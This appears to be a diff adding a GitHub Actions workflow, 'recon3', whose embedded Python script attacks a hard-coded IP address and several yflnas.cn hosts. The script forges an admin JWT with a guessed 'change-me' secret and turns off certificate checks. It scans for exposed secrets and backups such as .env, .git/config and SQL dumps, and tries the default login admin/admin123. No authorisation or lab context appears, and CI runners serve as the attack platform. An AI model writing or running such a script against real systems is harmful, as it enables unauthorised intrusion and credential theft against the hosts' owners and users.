@@ -1,0 +1,71 @@
+name: recon3
+
+on:
+  workflow_dispatch:
+    inputs:
+      target:
+        default: "34.92.105.115"
+
+jobs:
+  r:
+    runs-on: ubuntu-latest
+    timeout-minutes: 15
+    steps:
+      - name: paths
+        env:
+          T: ${{ github.event.inputs.target }}
+        run: |
+          python3 - <<'PY'
+          import json, socket, ssl, hmac, hashlib, base64, time, os
+          T = os.environ["T"]
+          def b64(b): return base64.urlsafe_b64encode(b).rstrip(b"=")
+          def jwt(secret="change-me", user="admin"):
+              h=b64(json.dumps({"alg":"HS256","typ":"JWT"},separators=(",",":")).encode())
+              p=b64(json.dumps({"username":user,"exp":int(time.time())+3600},separators=(",",":")).encode())
+              m=h+b"."+p
+              return (m+b"."+b64(hmac.new(secret.encode(),m,hashlib.sha256).digest())).decode()
+          tok=jwt()
+          def send(port, sni, host, method, path, body=None, timeout=8):
+              s=socket.create_connection((T,port),timeout=timeout)
+              c=ssl.create_default_context(); c.check_hostname=False; c.verify_mode=ssl.CERT_NONE
+              s=c.wrap_socket(s,server_hostname=sni)
+              h="%s %s HTTP/1.1\r\nHost: %s\r\nUser-Agent: Mozilla/5.0\r\nAccept: */*\r\nAuthorization: Bearer %s\r\n" % (method,path,host,tok)
+              if body: h+="Content-Type: application/json\r\nContent-Length: %d\r\n" % len(body)
+              h+="Connection: close\r\n\r\n"
+              s.sendall(h.encode()+(body or b""))
+              d=b""
+              while True:
+                  x=s.recv(16384)
+                  if not x: break
+                  d+=x
+                  if len(d)>60000: break
+              s.close(); return d
+          def probe(tag, port, sni, host, method, path, body=None):
+              try:
+                  d=send(port,sni,host,method,path,body)
+                  head=d.split(b"\r\n\r\n",1)[0].decode("latin-1")
+                  st=head.split("\r\n")[0]
+                  ct=[l for l in head.split("\r\n") if l.lower().startswith("content-type")]
+                  bd=d.split(b"\r\n\r\n",1)[-1]
+                  print("%-44s %-26s len=%-6d %s %s" % (tag, st, len(bd), (ct[0].split(":",1)[1].strip() if ct else "-"), bd[:60].decode("utf-8","ignore").replace("\n"," ")))
+              except Exception as e:
+                  print("%-44s ERR %s" % (tag, str(e)[:40]))
+          paths = ["/admin","/admin/","/admin/login","/admin/index.html","/admin.php","/admin.zip","/admin.tar.gz",
+                   "/backup","/backup.zip","/www.zip","/wwwroot.zip","/site.zip","/src.zip","/code.zip","/dist.zip",
+                   "/.git/config","/.git/HEAD","/.svn/entries","/.env","/.env.bak","/config.php.bak","/config.yaml",
+                   "/db.sql","/dump.sql","/backup.sql","/data.db","/rf4.db","/chat.db","/logs/","/log/",
+                   "/api/chat/admin/users","/api/chat/admin/overview","/api/chat/admin/settings",
+                   "/chat/","/chat/admin","/register","/portal/","/portal/api/profile","/healthz","/metrics",
+                   "/api/","/api","/swagger","/swagger.json","/openapi.json","/phpinfo.php","/.well-known/rf4-join.json"]
+          print("=== tiandao ===")
+          for p in paths:
+              probe("tiandao "+p, 443, "tiandao.yflnas.cn", "tiandao.yflnas.cn", "GET", p)
+          print("=== game ===")
+          for p in ["/api/chat/admin/users","/api/chat/admin/overview","/api/chat/auth/me","/chat/","/register","/portal/","/portal/api/profile","/healthz"]:
+              probe("game "+p, 443, "game.yflnas.cn", "game.yflnas.cn", "GET", p)
+          print("=== 8443 ===")
+          body=json.dumps({"username":"admin","password":"admin123"}).encode()
+          for host in ("admin.yflnas.cn","tiandao.yflnas.cn","game.yflnas.cn","localhost"):
+              probe("8443 "+host+" POST /api/login", 8443, host, host, "POST", "/api/login", body)
+              probe("8443 "+host+" GET /api/me", 8443, host, host, "GET", "/api/me")
+          PY
